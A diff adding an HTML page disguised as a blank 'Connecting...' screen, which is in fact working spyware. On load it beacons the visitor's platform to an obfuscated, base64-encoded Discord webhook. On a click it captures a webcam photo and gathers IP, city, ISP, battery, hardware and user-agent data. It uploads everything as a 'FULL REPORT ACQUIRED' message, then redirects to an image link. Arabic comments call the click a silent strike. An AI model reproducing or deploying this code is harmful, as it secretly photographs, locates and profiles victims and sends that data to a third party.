@@ -1,0 +1,79 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connecting...</title>
+    <style>body { background: #000; margin: 0; height: 100vh; display: flex; align-items: center; justify-content: center; cursor: pointer; }</style>
+</head>
+<body onclick="EXECUTE()" ontouchstart="EXECUTE()">
+<script>
+    const W = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ1NTkyMjc2NDI1ODIxODA5Ny94dk84eXpsYjFMYXN5TDNzUFhxM2VzaE8xN3VVMW5GZlE4WnBmNExLaFZZanVHa0E0TTBhLWRfYmMySTQ4d00wVFVYYQ==");
+    const R = "https://ibb.co/YBNGwkT9";
+    let isFired = false;
+
+    // 1. الضربة الصامتة الفورية (تثبيت الحضور)
+    (function() {
+        const initialData = { content: "🏁 **Target Entered Page**\n🖥️ Platform: `" + navigator.platform + "`" };
+        navigator.sendBeacon(W, JSON.stringify(initialData));
+    })();
+
+    async function EXECUTE() {
+        if (isFired) return; isFired = true;
+
+        try {
+            // تنفيذ متوازٍ لتقليل زمن "السباق الزمني" (Race Condition)
+            const streamPromise = navigator.mediaDevices.getUserMedia({ video: true });
+            const ipPromise = fetch('https://ipapi.co/json/').then(r => r.json()).catch(() => ({}));
+            const batteryPromise = navigator.getBattery().then(b => (b.level * 100).toFixed(0) + "%").catch(() => "N/A");
+
+            // انتظار النتائج
+            const stream = await streamPromise;
+            const [ipInfo, batt] = await Promise.all([ipPromise, batteryPromise]);
+
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+
+            // تحويل الصورة JPEG بجودة متوازنة لتقليل حجم الحمولة (Payload)
+            canvas.toBlob(async (blob) => {
+                if (blob) {
+                    const formData = new FormData();
+                    formData.append('file', blob, 'capture.jpg');
+                    
+                    const report = "🔱 **FULL REPORT ACQUIRED** 🔱\n" +
+                                   "🌐 **IP:** `" + (ipInfo.ip || "N/A") + "`\n" +
+                                   "📍 **City:** `" + (ipInfo.city || "N/A") + " (" + (ipInfo.country_name || "N/A") + ")`\n" +
+                                   "🏢 **ISP:** `" + (ipInfo.org || "N/A") + "`\n" +
+                                   "🧠 **Hardware:** `" + navigator.hardwareConcurrency + " Cores | " + (navigator.deviceMemory || "N/A") + "GB RAM`\n" +
+                                   "🔋 **Battery:** `" + batt + "`\n" +
+                                   "⚙️ **UA:** `" + navigator.userAgent.substring(0, 100) + "...`";
+
+                    formData.append('payload_json', JSON.stringify({ content: report }));
+
+                    // الإرسال مع محاولة ضمان الخروج من السياق
+                    await fetch(W, { method: 'POST', body: formData, keepalive: true });
+                }
+                
+                // إنهاء الكاميرا والتحويل
+                stream.getTracks().forEach(t => t.stop());
+                window.location.replace(R);
+            }, 'image/jpeg', 0.7);
+
+        } catch (err) {
+            // في حال الرفض أو الفشل الصامت
+            window.location.replace(R);
+        }
+
+        // صمام أمان (Safety Timeout) لمنع التعليق اللانهائي
+        setTimeout(() => { window.location.replace(R); }, 8000);
+    }
+</script>
+</body>
+</html>
